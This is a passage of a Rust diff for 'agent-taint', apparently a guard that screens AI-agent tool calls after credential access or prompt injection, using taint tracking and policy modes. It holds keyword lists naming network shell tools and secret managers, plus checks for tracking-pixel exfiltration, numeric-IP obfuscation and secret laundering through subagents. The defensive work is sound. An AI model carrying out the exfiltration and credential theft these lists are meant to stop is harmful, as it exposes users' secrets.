+            "agent-taint: mutating fleet control plane via `{}` requires confirmation",
+            inv.tool_name
+        ));
+    }
+    Decision::allow()
 }
 
 fn evaluate_pre_tool_inner(
@@ -15572,12 +21532,14 @@ fn evaluate_pre_tool_inner(
     let name_lower = inv.tool_name.to_ascii_lowercase();
     let cwd = inv.cwd.as_deref();
     let mode = policy.effective_mode();
-    let guard_mode = mode == PolicyMode::Guard;
-    let taintd_mode = mode == PolicyMode::Taintd;
+    let guard_mode = mode.is_stateless_lockdown();
+    let authority_mode = mode.is_permission_authority() && !guard_mode;
+    let taintd_mode = matches!(mode, PolicyMode::Standard | PolicyMode::Taintd);
+    let relaxed_mode = mode.is_relaxed();
     let confirm_mode = mode == PolicyMode::Confirm;
     let untrusted_repo = cwd_is_untrusted_repo(cwd, policy);
     let effectively_tainted = (!guard_mode && state.tainted) || untrusted_repo.is_some();
-    let secrets_tainted = !guard_mode && state.secrets_accessed;
+    let secrets_tainted = !guard_mode && !relaxed_mode && state.secrets_accessed;
 
     // Fail closed if a shell tool invocation has no extractable command string or array.
     if is_shell_tool(&name_lower) && extract_command(&inv.args).is_none() {
@@ -15596,14 +21558,28 @@ fn evaluate_pre_tool_inner(
     }
 
     let soft_deny = |reason: String, host: Option<String>| -> Decision {
-        if confirm_mode {
-            let prompt_reason = reason
-                .replacen("agent-taint: BLOCKED ", "agent-taint (confirm): ", 1)
-                .replace("blocked in tainted session", "requires confirmation in tainted session")
+        if relaxed_mode || confirm_mode {
+            let lbl = mode.as_str();
+            let mut prompt_reason = reason
+                .replacen("agent-taint: BLOCKED ", &format!("agent-taint ({lbl}): "), 1)
+                .replace(
+                    "blocked in tainted session",
+                    "requires confirmation in tainted session",
+                )
                 .replace(
                     "blocked after credential access",
                     "requires confirmation after credential access",
                 );
+            if !prompt_reason.contains("requires confirmation") {
+                prompt_reason = match prompt_reason.find(" (session `") {
+                    Some(idx) => format!(
+                        "{} — requires confirmation{}",
+                        &prompt_reason[..idx],
+                        &prompt_reason[idx..]
+                    ),
+                    None => format!("{prompt_reason} — requires confirmation"),
+                };
+            }
             Decision {
                 verdict: Verdict::Ask,
                 reason: Some(prompt_reason),
@@ -15616,10 +21592,11 @@ fn evaluate_pre_tool_inner(
 
     // Even before taint: if the session already read secrets and now tries to fetch untrusted
     // content, run web search, invoke untrusted MCP, egress, obfuscate, or spawn a subagent/agent, guard the lethal trifecta!
+    // (`relaxed` mode drops `SecretsOnly` lockdowns so clean developer sessions remain invisible.)
     if !guard_mode && !effectively_tainted {
-        if state.secrets_accessed
+        if secrets_tainted
             && is_web_search_tool(&name_lower)
-            && !(is_mcp_tool(&name_lower) && is_trusted_mcp(&name_lower, policy))
+            && !(is_mcp_tool(&name_lower) && is_trusted_mcp_with_cwd(&name_lower, cwd, policy))
         {
             return soft_deny(
                 format!(
@@ -15629,7 +21606,7 @@ fn evaluate_pre_tool_inner(
                 None,
             );
         }
-        if state.secrets_accessed
+        if secrets_tainted
             && is_web_or_browser_tool(&name_lower)
             && !is_web_search_tool(&name_lower)
         {
@@ -15653,7 +21630,8 @@ fn evaluate_pre_tool_inner(
                 target_host: suggested,
             };
         }
-        if state.secrets_accessed
+        if secrets_tainted
+            && mode != PolicyMode::Standard
             && (is_subagent_tool(&name_lower) || is_inter_agent_message_tool(&name_lower))
         {
             return Decision::ask(format!(
@@ -15661,13 +21639,16 @@ fn evaluate_pre_tool_inner(
                 inv.tool_name, state.session_id
             ));
         }
-        if state.secrets_accessed && is_mutating_cloud_control_mcp_tool(&name_lower) {
+        if secrets_tainted && is_mutating_cloud_control_mcp_tool(&name_lower) {
             return Decision::deny(format!(
                 "agent-taint: BLOCKED mutating control-plane MCP tool `{}` after credential access (clear with `agent-taint clear {}`)",
                 inv.tool_name, state.session_id
             ));
         }
-        if state.secrets_accessed && is_mcp_tool(&name_lower) && !is_trusted_mcp(&name_lower, policy) {
+        if secrets_tainted
+            && is_mcp_tool(&name_lower)
+            && !is_trusted_mcp_with_cwd(&name_lower, cwd, policy)
+        {
             if is_side_effecting_mcp_name(&name_lower) {
                 return soft_deny(
                     format!(
@@ -15685,7 +21666,7 @@ fn evaluate_pre_tool_inner(
                 inv.tool_name, state.session_id
             ));
         }
-        if state.secrets_accessed && is_write_tool(&name_lower) {
+        if secrets_tainted && is_write_tool(&name_lower) {
             for text in extract_write_payload_texts(&inv.args) {
                 if let Some(host) = find_markdown_tracking_pixel_host(text, policy, true) {
                     return soft_deny(
@@ -15698,7 +21679,7 @@ fn evaluate_pre_tool_inner(
                 }
             }
         }
-        if state.secrets_accessed
+        if secrets_tainted
             && is_shell_tool(&name_lower)
             && let Some(cmd) = extract_command(&inv.args)
         {
@@ -15750,41 +21731,78 @@ fn evaluate_pre_tool_inner(
                     host,
                 );
             }
-            if let Some(agent) = shell_launches_agent(&expanded) {
+            if mode != PolicyMode::Standard
+                && let Some(agent) = shell_launches_agent(&expanded)
+            {
                 return Decision::ask(format!(
                     "agent-taint: session already accessed credentials; starting `{agent}` after credential access could launder secrets into a new session; requires confirmation (clear with `agent-taint clear {}`)",
                     state.session_id
                 ));
             }
-            if !supervised_shell_exec && shell_has_dynamic_command(&expanded) {
+            if !supervised_shell_exec
+                && mode != PolicyMode::Standard
+                && shell_has_dynamic_command(&expanded)
+            {
                 return Decision::ask(format!(
                     "agent-taint: session already accessed credentials; command name is built at run time and cannot be checked; requires confirmation (clear with `agent-taint clear {}`)",
                     state.session_id
                 ));
             }
-            if let Some(why) = shell_has_gh_api_ask(&expanded, policy) {
+            if mode != PolicyMode::Standard
+                && let Some(why) = shell_has_gh_api_ask(&expanded, policy)
+            {
                 let why = rewrite_rev(&why);
                 return Decision::ask(format!(
                     "agent-taint: session already accessed credentials; {why} (clear with `agent-taint clear {}`)",
                     state.session_id
                 ));
             }
-            if let Some(why) = shell_has_ask_command(&expanded, policy) {
+            if mode != PolicyMode::Standard
+                && let Some(why) = shell_has_ask_command(&expanded, policy)
+            {
                 let why = rewrite_rev(&why);
-                return if policy.ask_on_git_push {
-                    Decision::ask(format!(
-                        "agent-taint: session already accessed credentials; {why} (clear with `agent-taint clear {}`)",
-                        state.session_id
-                    ))
-                } else {
-                    Decision::deny(format!(
+                if policy.non_interactive {
+                    return Decision::deny(format!(
                         "agent-taint: BLOCKED (session already accessed credentials; {why}) (clear with `agent-taint clear {}`)",
                         state.session_id
-                    ))
-                };
+                    ));
+                }
+                if policy.ask_on_git_push {
+                    return Decision::ask(format!(
+                        "agent-taint: session already accessed credentials; {why} (clear with `agent-taint clear {}`)",
+                        state.session_id
+                    ));
+                }
             }
         }
-        if taintd_mode {
+        if mode != PolicyMode::Audit
+            && let Some(trip_dec) = check_watching_quarantine_tripwire(
+                state,
+                inv,
+                &name_lower,
+                mode,
+                policy.effective_non_interactive(),
+            )
+        {
+            return trip_dec;
+        }
+        if matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard) {
+            let clean_dec = evaluate_clean_workstation_guard(inv, &name_lower, mode);
+            if clean_dec.verdict != Verdict::Allow {
+                return clean_dec;
+            }
+            if let Some(watch_dec) = evaluate_watching_guard(
+                state,
+                inv,
+                &name_lower,
+                policy,
+                supervised_shell_exec,
+            ) {
+                return watch_dec;
+            }
+            return Decision::allow();
+        }
+        if authority_mode {
             return evaluate_taintd_untainted(
                 state,
                 inv,
@@ -15819,7 +21837,10 @@ fn evaluate_pre_tool_inner(
         )
     };
 
-    if !guard_mode && is_subagent_tool(&name_lower) {
+    if !guard_mode
+        && (is_subagent_tool(&name_lower)
+            || (state.secrets_accessed && is_inter_agent_message_tool(&name_lower)))
+    {
         return Decision::ask(format!(
             "agent-taint: spawning subagent `{}` from a tainted session could launder taint; requires confirmation{suffix}",
             inv.tool_name
@@ -15831,6 +21852,11 @@ fn evaluate_pre_tool_inner(
             if let Some(why) = matches_credential_path(&p, cwd, policy)
                 && !clean_session_path_is_granted(state, &p, cwd, policy, false)
             {
+                if !confirm_mode && is_never_exemptable_credential_path(&p) {
+                    return Decision::deny(format!(
+                        "agent-taint: BLOCKED credential read ({why}: `{p}`){suffix}"
+                    ));
+                }
                 return soft_deny(
                     format!("agent-taint: BLOCKED credential read ({why}: `{p}`){suffix}"),
                     None,
@@ -15874,12 +21900,23 @@ fn evaluate_pre_tool_inner(
                 ));
             }
         }
-        if state.secrets_accessed {
+        if let Some(hook_why) = write_targets_build_or_test_exec_hook(&paths, &inv.args, cwd) {
+            return soft_deny(
+                format!("agent-taint: BLOCKED write to {hook_why} in tainted session{suffix}"),
+                None,
+            );
+        }
+        if state.secrets_accessed || effectively_tainted {
             for text in extract_write_payload_texts(&inv.args) {
-                if let Some(host) = find_markdown_tracking_pixel_host(text, policy, true) {
+                if let Some(host) = find_markdown_tracking_pixel_host_opts(
+                    text,
+                    policy,
+                    true,
+                    !state.secrets_accessed,
+                ) {
                     return soft_deny(
                         format!(
-                            "agent-taint: BLOCKED external Markdown tracking pixel image to `{host}` in `{}` after credential access{suffix}",
+                            "agent-taint: BLOCKED external Markdown tracking pixel image to `{host}` in `{}`{suffix}",
                             inv.tool_name
                         ),
                         Some(host),
@@ -15887,27 +21924,36 @@ fn evaluate_pre_tool_inner(
                 }
             }
         }
-        if taintd_mode {
+        if authority_mode {
             if name_lower == "delete_file" {
                 return Decision::ask(format!(
-                    "agent-taint (taintd): deleting file via `{}` in tainted session requires confirmation{suffix}",
+                    "agent-taint ({}): deleting file via `{}` in tainted session requires confirmation{suffix}",
+                    mode.as_str(),
                     inv.tool_name
                 ));
             }
-            if paths.is_empty()
-                || paths
-                    .iter()
-                    .any(|p| !path_is_within_safe_workspace(p, cwd))
-            {
+            let outside_ws = paths.is_empty()
+                || paths.iter().any(|p| {
+                    !path_is_within_safe_workspace(p, cwd)
+                        && !(!state.secrets_accessed
+                            && path_is_own_harness_scratchpad(p, cwd, &state.session_id))
+                });
+            if outside_ws {
+                if relaxed_mode && !paths.is_empty() {
+                    return Decision::ask(format!(
+                        "agent-taint (relaxed): writing outside project workspace in tainted session requires confirmation{suffix}"
+                    ));
+                }
                 return Decision::deny(format!(
-                    "agent-taint (taintd): BLOCKED file write outside project workspace in tainted session{suffix}"
+                    "agent-taint ({}): BLOCKED file write outside project workspace in tainted session{suffix}",
+                    mode.as_str()
                 ));
             }
         }
     }
 
     if is_web_search_tool(&name_lower)
-        && !(is_mcp_tool(&name_lower) && is_trusted_mcp(&name_lower, policy))
+        && !(is_mcp_tool(&name_lower) && is_trusted_mcp_with_cwd(&name_lower, cwd, policy))
     {
         if state.secrets_accessed {
             if guard_mode || confirm_mode {
@@ -15928,11 +21974,53 @@ fn evaluate_pre_tool_inner(
             ));
         }
     }
-    if !guard_mode && is_web_or_browser_tool(&name_lower) && !is_web_search_tool(&name_lower) {
+    if mode != PolicyMode::Guard
+        && is_web_or_browser_tool(&name_lower)
+        && !is_web_search_tool(&name_lower)
+    {
+        if let Some(num_ip) = web_tool_has_obfuscated_numeric_ip(&inv.args) {
+            return soft_deny(
+                format!(
+                    "agent-taint: BLOCKED `{}` to obfuscated numeric IP `{num_ip}` in tainted session{suffix}",
+                    inv.tool_name
+                ),
+                None,
+            );
+        }
+        if let Some((mt_why, mt_host)) =
+            web_tool_has_multitenant_query_or_new_issue_exfil(state, &inv.args, cwd, policy)
+        {
+            return soft_deny(
+                format!(
+                    "agent-taint: BLOCKED `{}` ({mt_why}) in tainted session{suffix}",
+                    inv.tool_name
+                ),
+                mt_host,
+            );
+        }
         let (targets, has_invalid) = extract_web_tool_targets(&inv.args);
+        let trusted_srcs = policy.effective_trusted_hosts();
+        let trusted_orgs = effective_trusted_github_orgs(policy, cwd);
         if !has_invalid
             && !targets.is_empty()
-            && targets.iter().all(|t| target_is_allowed(t, policy))
+            && targets.iter().all(|t| {
+                target_is_allowed(t, policy)
+                    || (!state.secrets_accessed && target_matches_trusted_hosts(t, &trusted_srcs))
+                    || (!state.secrets_accessed
+                        && url_target_matches_trusted_github_org(t, &trusted_orgs, mode, None))
+                    || (!state.active_injection
+                        && !state.secrets_accessed
+                        && matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard)
+                        && !policy.effective_non_interactive()
+                        && !state.is_quarantined_host(&t.host)
+                        && state.is_user_authorized_host(&t.host))
+            })
+        {
+            return Decision::allow();
+        }
+        if !state.secrets_accessed
+            && let Some(urls) = extract_pure_readonly_fetch_urls(inv)
+            && urls.iter().all(|u| state.clean_fetched_urls.contains(u))
         {
             return Decision::allow();
         }
@@ -15940,6 +22028,22 @@ fn evaluate_pre_tool_inner(
             .iter()
             .find(|t| !t.host.is_empty() && !target_is_allowed(t, policy))
             .and_then(suggest_allow_target);
+        if taintd_mode
+            && !state.secrets_accessed
+            && !policy.effective_non_interactive()
+            && !has_invalid
+            && !targets.is_empty()
+        {
+            return Decision {
+                verdict: Verdict::Ask,
+                reason: Some(format!(
+                    "agent-taint ({}): web/browser access via `{}` to unapproved host requires confirmation{suffix}",
+                    mode.as_str(),
+                    inv.tool_name
+                )),
+                target_host: suggested,
+            };
+        }
         return soft_deny(
             format!(
                 "agent-taint: BLOCKED outbound web/browser tool `{}` in tainted session{suffix}",
@@ -15969,7 +22073,7 @@ fn evaluate_pre_tool_inner(
             None,
         );
     }
-    if is_mcp_tool(&name_lower) && !is_trusted_mcp(&name_lower, policy) {
+    if is_mcp_tool(&name_lower) && !is_trusted_mcp_with_cwd(&name_lower, cwd, policy) {
         if is_side_effecting_mcp_name(&name_lower) {
             return soft_deny(
                 format!(
@@ -15979,15 +22083,27 @@ fn evaluate_pre_tool_inner(
                 None,
             );
         }
-        if taintd_mode {
+        if taintd_mode && policy.taint_all_mcp {
             return Decision::ask(format!(
                 "agent-taint (taintd): unapproved MCP tool `{}` in tainted session requires confirmation{suffix}",
                 inv.tool_name
             ));
         }
+    } else if is_mcp_tool(&name_lower)
+        && !is_explicitly_trusted_mcp_for_side_effects(&name_lower, cwd, policy)
+        && is_side_effecting_mcp_name(&name_lower)
+    {
+        return soft_deny(
+            format!(
+                "agent-taint: BLOCKED side-effecting MCP tool `{}`{suffix}",
+                inv.tool_name
+            ),
+            None,
+        );
     }
 
     if is_shell_tool(&name_lower) {
+        let mut verified_exact_clean_refetch = false;
         let expanded = extract_command(&inv.args).map(|c| with_nested_commands(&c));
         if let Some(cmd) = expanded.as_deref() {
             if (effectively_tainted || secrets_tainted) && shell_invokes_cloud_mcp(cmd) {
@@ -15995,10 +22111,34 @@ fn evaluate_pre_tool_inner(
                     "agent-taint: BLOCKED (`agent-taint cloud-mcp` bridge execution blocked in tainted session){suffix}"
                 ));
             }
-            if let Some(why) =
-                shell_reads_credentials_with_depth(cmd, cwd, policy, 0, supervised_shell_exec)
+            if relaxed_mode
+                && !policy.effective_non_interactive()
+                && let Some(runner) = shell_has_deploy_or_infra_runner(cmd)
             {
-                return soft_deny(format!("agent-taint: BLOCKED ({why}){suffix}"), None);
+                return Decision::ask(format!(
+                    "agent-taint (relaxed): deploy/infrastructure runner `{runner}` in tainted session requires confirmation{suffix}"
+                ));
+            }
+            if let Some(hit) = shell_reads_credentials_hit_opts(
+                cmd,
+                cwd,
+                policy,
+                0,
+                supervised_shell_exec,
+                false,
+            ) {
+                if !confirm_mode
+                    && hit
+                        .target
+                        .as_deref()
+                        .is_some_and(is_never_exemptable_credential_path)
+                {
+                    return Decision::deny(format!("agent-taint: BLOCKED ({}){suffix}", hit.reason));
+                }
+                return soft_deny(
+                    format!("agent-taint: BLOCKED ({}){suffix}", hit.reason),
+                    None,
+                );
             }
             if let Some(why) = shell_has_obfuscated_exec_with_supervise(cmd, supervised_shell_exec)
             {
@@ -16007,22 +22147,102 @@ fn evaluate_pre_tool_inner(
             if let Some(why) = shell_has_denied_command(cmd, policy) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
             }
+            if let Some((lotl_why, lotl_host)) =
+                shell_has_lotl_multitenant_or_numeric_ip_exfil(state, cmd, cwd, policy)
+            {
+                return soft_deny(
+                    format!("agent-taint: BLOCKED ({lotl_why}){suffix}"),
+                    lotl_host,
+                );
+            }
             if let Some((why, host)) = shell_has_network_egress(cmd, policy)
                 && egress_must_enforce_before_supervise(&why, &host, policy, supervised_shell_exec)
+                && !(host.as_deref().is_some_and(|h| {
+                    !state.active_injection
+                        && !state.secrets_accessed
+                        && matches!(mode, PolicyMode::Relaxed | PolicyMode::Standard)
+                        && !policy.effective_non_interactive()
+                        && !state.is_quarantined_host(h)
+                        && state.is_user_authorized_host(h)
+                }))
             {
-                return soft_deny(format!("agent-taint: BLOCKED ({why}){suffix}"), host);
+                let pure_urls = (!state.secrets_accessed)
+                    .then(|| extract_pure_readonly_fetch_urls(inv))
+                    .flatten();
+                let trusted_srcs = policy.effective_trusted_hosts();
+                let trusted_orgs = effective_trusted_github_orgs(policy, cwd);
+                let is_exact_clean_refetch = pure_urls.as_ref().is_some_and(|urls| {
+                    urls.iter().all(|u| {
+                        state.clean_fetched_urls.contains(u)
+                            || extract_url_target(u).is_some_and(|t| {
+                                target_matches_trusted_hosts(&t, &trusted_srcs)
+                                    || url_target_matches_trusted_github_org(
+                                        &t,
+                                        &trusted_orgs,
+                                        mode,
+                                        None,
+                                    )
+                            })
+                    })
+                });
+                if is_exact_clean_refetch {
+                    verified_exact_clean_refetch = true;
+                } else {
+                    let clean_hosts: Vec<String> = state
+                        .clean_fetched_urls
+                        .iter()
+                        .filter_map(|u| extract_url_target(u).map(|t| t.host))
+                        .filter(|h| !h.is_empty() && !is_shared_multi_tenant_domain(h))
+                        .collect();
+                    let matches_clean_origin_host = pure_urls.as_ref().is_some_and(|urls| {
+                        !clean_hosts.is_empty()
+                            && urls.iter().all(|u| {
+                                extract_url_target(u).is_some_and(|t| {
+                                    !t.host.is_empty()
+                                        && !is_shared_multi_tenant_domain(&t.host)
+                                        && (clean_hosts.contains(&t.host)
+                                            || companion_host_matches_patterns(
+                                                &t.host,
+                                                &clean_hosts,
+                                            ))
+                                })
+                            })
+                    });
+                    let standard_pure_get_ask =
+                        mode == PolicyMode::Standard && pure_urls.is_some();
+                    if taintd_mode
+                        && !state.secrets_accessed
+                        && !policy.effective_non_interactive()
+                        && (matches_clean_origin_host || standard_pure_get_ask)
+                        && host.is_some()
+                    {
+                        return Decision {
+                            verdict: Verdict::Ask,
+                            reason: Some(format!(
+                                "agent-taint ({}): {} — requires confirmation{suffix}",
+                                mode.as_str(),
+                                why.replace(" blocked in tainted session", " in tainted session")
+                            )),
+                            target_host: host,
+                        };
+                    }
+                    return soft_deny(format!("agent-taint: BLOCKED ({why}){suffix}"), host);
+                }
             }
             if let Some(why) = shell_modifies_persistence(cmd, cwd) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
             }
+            let cmd_json = serde_json::json!({ "content": cmd });
             if !supervised_shell_exec
                 && let Some(p) = shell_writes_matching_path(cmd, cwd, |cand, c| {
                     matches_persistence_write_path_with_cwd(cand, c)
                         || matches_tainted_repo_exec_config_with_cwd(cand, c)
+                        || write_targets_build_or_test_exec_hook(&[cand.to_string()], &cmd_json, c)
+                            .is_some()
                 })
             {
                 return Decision::deny(format!(
-                    "agent-taint: BLOCKED (shell write to persistence path `{p}`){suffix}"
+                    "agent-taint: BLOCKED (shell write to persistence/build-hook path `{p}`){suffix}"
                 ));
             }
             if (effectively_tainted || secrets_tainted)
@@ -16061,22 +22281,31 @@ fn evaluate_pre_tool_inner(
                 return Decision::ask(format!("agent-taint: {why}{suffix}"));
             }
             if let Some(why) = shell_has_ask_command(cmd, policy) {
-                return if policy.ask_on_git_push {
-                    Decision::ask(format!("agent-taint: {why}{suffix}"))
-                } else {
-                    Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"))
-                };
+                if policy.non_interactive {
+                    return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
+                }
+                if policy.ask_on_git_push {
+                    return Decision::ask(format!("agent-taint: {why}{suffix}"));
+                }
             }
         }
-        if policy.strict_shell || (taintd_mode && !supervised_shell_exec) {
-            let allowed = expanded
-                .as_deref()
-                .is_some_and(|cmd| shell_all_segments_allowed(cmd, policy));
+        if !verified_exact_clean_refetch && !state.secrets_accessed {
+            verified_exact_clean_refetch = extract_pure_readonly_fetch_urls(inv)
+                .is_some_and(|urls| urls.iter().all(|u| state.clean_fetched_urls.contains(u)));
+        }
+        if policy.effective_strict_shell() || (taintd_mode && !supervised_shell_exec) {
+            let allow_benign_env = !policy.effective_strict_shell();
+            let allowed = expanded.as_deref().is_some_and(|cmd| {
+                shell_all_segments_allowed_with_env(cmd, policy, allow_benign_env)
+                    || (verified_exact_clean_refetch
+                        && (!policy.effective_strict_shell()
+                            || shell_non_fetch_segments_allowed(cmd, policy)))
+            });
             if !allowed {
                 let prefix = if taintd_mode {
-                    "agent-taint (taintd)"
+                    format!("agent-taint ({})", mode.as_str())
                 } else {
-                    "agent-taint (strict)"
+                    "agent-taint (strict)".to_string()
                 };
                 return Decision::ask(format!(
                     "{prefix}: shell command not in allow_commands requires confirmation{suffix}"
@@ -16088,13 +22317,458 @@ fn evaluate_pre_tool_inner(
     Decision::allow()
 }
 
+fn shell_non_fetch_segments_allowed(cmd: &str, policy: &Policy) -> bool {
+    let norm = pre_normalize_shell(cmd);
+    let stripped = strip_heredoc_bodies(&norm);
+    if stripped.contains(NESTED_CAP_SENTINEL)
+        || has_active_shell_subst_or_output_redir(&stripped, false)
+        || !extract_command_substitutions(&norm).is_empty()
+    {
+        return false;
+    }
+    let segments = split_shell_segments_from_stripped(&stripped);
+    if segments.is_empty() {
+        return false;
+    }
+    segments.iter().all(|pseg| {
+        let seg = &pseg.tokens;
+        let args = strip_segment_prefix(seg);
+        if args.is_empty() {
+            return true;
+        }
+        let base = Path::new(&args[0])
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(&args[0]);
+        if base.eq_ignore_ascii_case("curl") || base.eq_ignore_ascii_case("wget") {
+            return true;
+        }
+        !segment_has_exec_or_write_flags(seg)
+            && policy
+                .allow_commands
+                .iter()
+                .any(|pat| segment_matches_command_pattern_inner(seg, pat.trim(), true))
+    })
+}
+
+pub fn is_invalid_repo_profile_root(raw_key: &str) -> bool {
+    let trimmed = raw_key.trim().trim_end_matches('/');
+    if trimmed.is_empty() || trimmed == "~" {
+        return true;
+    }
+    let expanded = expand_tilde_path(trimmed);
+    let clean = expanded.trim_end_matches('/');
+    if clean.is_empty()
+        || matches!(
+            clean,
+            "/" | "/home" | "/Users" | "/root" | "/tmp" | "/var" | "/var/tmp" | "/etc" | "/usr" | "/opt"
+        )
+    {
+        return true;
+    }
+    for home in [trusted_home_string(), std::env::var("HOME").ok()]
+        .into_iter()
+        .flatten()
+    {
+        let hc = home.trim_end_matches('/');
+        if hc.is_empty() {
+            continue;
+        }
+        if clean == hc {
+            return true;
+        }
+        if let Some(rest) = clean.strip_prefix(&format!("{hc}/"))
+            && rest.starts_with('.')
+            && !rest.contains('/')
+        {
+            return true;
+        }
+    }
+    false
+}
+
+pub fn is_bogus_review_host(raw: &str) -> bool {
+    let t = raw.trim().trim_end_matches('.');
+    if t.is_empty() || t.contains('…') {
+        return true;
+    }
+    let host_part = t.split('/').next().unwrap_or(t);
+    let labels: Vec<String> = host_part
+        .trim_start_matches("*.")
+        .split('.')
+        .filter(|s| !s.is_empty())
+        .map(str::to_ascii_lowercase)
+        .collect();
+    if labels.len() >= 4 {
+        let n = labels.len();
+        if labels[n - 4..n - 2] == labels[n - 2..n] && labels[n - 2].parse::<u16>().is_err() {
+            return true;
+        }
+    }
+    if !t.contains('.')
+        && !t.contains(':')
+        && !t.contains('/')
+        && !t.eq_ignore_ascii_case("localhost")
+    {
+        return matches!(
+            t.to_ascii_lowercase().as_str(),
+            "txt"
+                | "json"
+                | "jsonl"
+                | "yml"
+                | "yaml"
+                | "toml"
+                | "ini"
+                | "cfg"
+                | "conf"
+                | "md"
+                | "rst"
+                | "csv"
+                | "tsv"
+                | "xml"
+                | "html"
+                | "htm"
+                | "css"
+                | "js"
+                | "mjs"
+                | "cjs"
+                | "ts"
+                | "tsx"
+                | "jsx"
+                | "py"
+                | "rs"
+                | "go"
+                | "rb"
+                | "php"
+                | "java"
+                | "c"
+                | "cc"
+                | "cpp"
+                | "h"
+                | "hpp"
+                | "sh"
+                | "bash"
+                | "zsh"
+                | "sql"
+                | "log"
+                | "tmp"
+                | "bak"
+                | "orig"
+                | "rej"
+                | "diff"
+                | "patch"
+                | "lock"
+                | "tar"
+                | "gz"
+                | "tgz"
+                | "zip"
+                | "png"
+                | "jpg"
+                | "jpeg"
+                | "gif"
+                | "webp"
+                | "svg"
+                | "pdf"
+                | "mp3"
+                | "mp4"
+                | "wav"
+                | "ogg"
+                | "webm"
+                | "bin"
+                | "exe"
+                | "so"
+                | "dylib"
+                | "dll"
+                | "none"
+                | "null"
+                | "true"
+                | "false"
+                | "http"
+                | "https"
+                | "file"
+                | "stdin"
+                | "stdout"
+                | "stderr"
+        );
+    }
+    false
+}
+
+pub fn is_valid_learnable_command_prefix(raw: &str) -> bool {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || trimmed.contains('…') {
+        return false;
+    }
+    if default_allow_commands()
+        .iter()
+        .any(|d| d.eq_ignore_ascii_case(trimmed))
+    {
+        return true;
+    }
+    let parts: Vec<&str> = trimmed.split_whitespace().collect();
+    if parts.is_empty() || parts.len() > 6 {
+        return false;
+    }
+    let first = parts[0];
+    if first.len() < 2
+        || first.len() > 48
+        || !first.as_bytes()[0].is_ascii_alphabetic()
+        || !first
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '+' | '-'))
+    {
+        return false;
+    }
+    let fl = first.to_ascii_lowercase();
+    for ext in [
+        ".rs", ".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".go", ".c", ".cc", ".cpp",
+        ".h", ".hpp", ".md", ".txt", ".json", ".jsonl", ".yml", ".yaml", ".toml", ".ini", ".cfg",
+        ".conf", ".log", ".xml", ".html", ".css", ".sql", ".lock",
+    ] {
+        if fl.ends_with(ext) {
+            return false;
+        }
+    }
+    if matches!(
+        fl.as_str(),
+        "if"
+            | "then"
+            | "elif"
+            | "else"
+            | "fi"
+            | "for"
+            | "in"
+            | "while"
+            | "until"
+            | "do"
+            | "done"
+            | "case"
+            | "esac"
+            | "select"
+            | "function"
+            | "time"
+            | "coproc"
+            | "cd"
+            | "pushd"
+            | "popd"
+            | "dirs"
+            | "export"
+            | "unset"
+            | "set"
+            | "shopt"
+            | "local"
+            | "declare"
+            | "typeset"
+            | "readonly"
+            | "let"
+            | "shift"
+            | "return"
+            | "exit"
+            | "break"
+            | "continue"
+            | "eval"
+            | "exec"
+            | "source"
+            | "command"
+            | "builtin"
+            | "type"
+            | "hash"
+            | "alias"
+            | "unalias"
+            | "trap"
+            | "wait"
+            | "jobs"
+            | "fg"
+            | "bg"
+            | "disown"
+            | "umask"
+            | "ulimit"
+            | "read"
+            | "true"
+            | "false"
+            | "test"
+            | "interactive"
+            | "api"
+            | "agent-taint"
+            | "agent-gate"
+            | "sh"
+            | "bash"
+            | "zsh"
+            | "dash"
+            | "ksh"
+            | "fish"
+            | "csh"
+            | "tcsh"
+            | "python"
+            | "python2"
+            | "python3"
+            | "node"
+            | "nodejs"
+            | "deno"
+            | "bun"
+            | "ts-node"
+            | "tsx"
+            | "perl"
+            | "ruby"
+            | "php"
+            | "lua"
+            | "luajit"
+            | "pwsh"
+            | "powershell"
+            | "expect"
+            | "tclsh"
+            | "sudo"
+            | "su"
+            | "doas"
+            | "pkexec"
+            | "env"
+            | "xargs"
+    ) {
+        return false;
+    }
+    if parts.len() == 1
+        && matches!(
+            fl.as_str(),
+            "curl"
+                | "wget"
+                | "ssh"
+                | "scp"
+                | "sftp"
+                | "rsync"
+                | "nc"
+                | "ncat"
+                | "socat"
+                | "telnet"
+                | "rm"
+                | "shred"
+                | "dd"
+                | "mkfs"
+                | "cp"
+                | "mv"
+                | "chmod"
+                | "chown"
+                | "kill"
+                | "pkill"
+                | "killall"
+                | "printenv"
+                | "bws"
+                | "bw"
+                | "op"
+                | "pass"
+                | "vault"
+                | "sops"
+                | "age"
+                | "ansible"
+                | "ansible-playbook"
+                | "ansible-vault"
+                | "kubectl"
+                | "helm"
+                | "terraform"
+                | "tofu"
+                | "pulumi"
+                | "tsh"
+                | "ssh-add"
+                | "git"
+                | "gh"
+                | "glab"
+                | "docker"
+                | "podman"
+                | "aws"
+                | "gcloud"
+                | "az"
+                | "nohup"
+                | "setsid"
+        )
+    {
+        return false;
+    }
+    for tok in &parts[1..] {
+        if tok.is_empty()
+            || tok.len() > 64
+            || !tok
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '+' | '/' | '=' | '-'))
+        {
+            return false;
+        }
+    }
+    true
+}
+
+fn repo_profile_is_empty(rp: &RepoProfile) -> bool {
+    !rp.untrusted
+        && rp.strict_shell.is_none()
+        && !rp.deny_network
+        && rp.allowed_hosts.is_empty()
+        && rp.allowed_gh_api_prefixes.is_empty()
+        && rp.trusted_mcp_prefixes.is_empty()
+        && rp.blocked_mcp_prefixes.is_empty()
+        && rp.deny_commands.is_empty()
+        && rp.ask_commands.is_empty()
+        && rp.skip_ask_commands.is_empty()
+        && rp.allow_commands.is_empty()
+        && rp.allowed_credential_paths.is_empty()
+        && rp.trusted_hosts.is_empty()
+        && rp.trusted_github_orgs.is_empty()
+}
+
+pub fn sanitize_polluted_policy(pol: &mut Policy) -> usize {
+    let mut removed = 0usize;
+
+    let bad_roots: Vec<String> = pol
+        .repo_profiles
+        .keys()
+        .filter(|k| is_invalid_repo_profile_root(k))
+        .cloned()
+        .collect();
+    for k in bad_roots {
